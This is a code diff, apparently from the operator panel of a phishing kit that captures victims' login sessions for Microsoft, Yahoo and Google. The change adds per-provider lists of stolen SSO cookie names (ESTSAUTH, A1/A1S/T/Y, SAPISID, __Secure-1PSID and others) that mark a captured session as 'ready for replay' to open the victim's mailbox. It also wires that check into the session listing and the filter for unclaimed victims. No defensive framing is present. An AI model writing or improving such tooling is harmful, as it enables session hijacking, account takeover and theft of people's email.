@@ -107,24 +107,38 @@ const claims = new Map();
 
 // A session is READY for replay when its latest cookie jar actually carries the
 // SSO cookies that grant mailbox access.
-const SSO_COOKIE = /^(ESTSAUTH|ESTSAUTHPERSISTENT|ESTSAUTHLIGHT)$/;
-function sessionReady(id) {
+// Per-target SSO cookie names that mean "the mailbox will open". Keyed by
+// phishlet so Yahoo (A1/A1S/T/Y) and Google aren't judged by the Microsoft
+// ESTSAUTH set — otherwise a healthy Yahoo capture never reads as READY.
+const READY_NAMES = {
+  microsoft: ['ESTSAUTH', 'ESTSAUTHPERSISTENT', 'ESTSAUTHLIGHT'],
+  yahoo: ['A1', 'A1S', 'T', 'Y'],
+  google: ['SAPISID', '__Secure-1PSID', '__Secure-3PSID', '__Secure-1PSIDTS']
+};
+function readyNames(phishlet) { return READY_NAMES[phishlet] || READY_NAMES.microsoft; }
+
+function sessionReady(id, phishlet) {
+  const names = readyNames(phishlet);
   const db = sideDb();
   if (db) {
-    // `instr` on the latest snapshot beats JSON.parse for the list view (500
-    // sessions x tens of KB): no allocation, scanned in SQLite.
+    // `instr` in SQLite beats JSON.parse for the list view (500 sessions x tens
+    // of KB): no allocation. Exact `"name":"X"` so A1 does not match A1S.
     try {
-      const row = rq('select instr(cookies_json, ?) as hit from snapshots where session_id = ? order by at desc limit 1').get('"name":"ESTSAUTH', id);
-      return !!row && row.hit > 0;
+      const sql = 'select (' + names.map(() => 'instr(cookies_json, ?) > 0').join(' or ') + ') as hit from snapshots where session_id = ? order by at desc limit 1';
+      const args = names.map((n) => '"name":"' + n + '"');
+      args.push(id);
+      const row = rq(sql).get.apply(null, args);
+      return !!row && !!row.hit;
     } catch (e) { /* fall through */ }
   }
   try {
     const latest = engine.db && engine.db.latestCookies(id);
     if (!latest || !Array.isArray(latest.cookies)) return false;
-    return latest.cookies.some((c) => SSO_COOKIE.test(c.name));
+    const set = new Set(names.map((n) => String(n).toLowerCase()));
+    return latest.cookies.some((c) => set.has(String(c.name).toLowerCase()));
   } catch (e) { return false; }
 }
-function withReady(list) { return list.map((s) => ({ ...s, ready: sessionReady(s.id) })); }
+function withReady(list) { return list.map((s) => ({ ...s, ready: sessionReady(s.id, s.phishlet) })); }
 
 function esc(s) {
   return String(s == null ? '' : s).replace(/[&<>"]/g, (ch) => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;' }[ch]));
@@ -197,7 +211,7 @@ function detailFor(id) {
         phishletInfo: phishletInfoFor(row.phishlet),
         captures: captures.length,
         snapshots: snapCount,
-        ready: sessionReady(id)
+        ready: sessionReady(id, row.phishlet)
       };
     } catch (e) { /* fall through to the engine path */ }
   }
@@ -1164,7 +1178,7 @@ const admin = http.createServer(async (req, res) => {
     const out = [];
     for (const s of all) {
       if (claims.has(s.id)) continue;
-      if (wantReady && !sessionReady(s.id)) continue;
+      if (wantReady && !sessionReady(s.id, s.phishlet)) continue;
       const stamp = Number(s.last_seen || s.first_seen || 0);
       if (stamp < cutoff) continue;
       if (Date.now() - stamp < quietMs) continue;
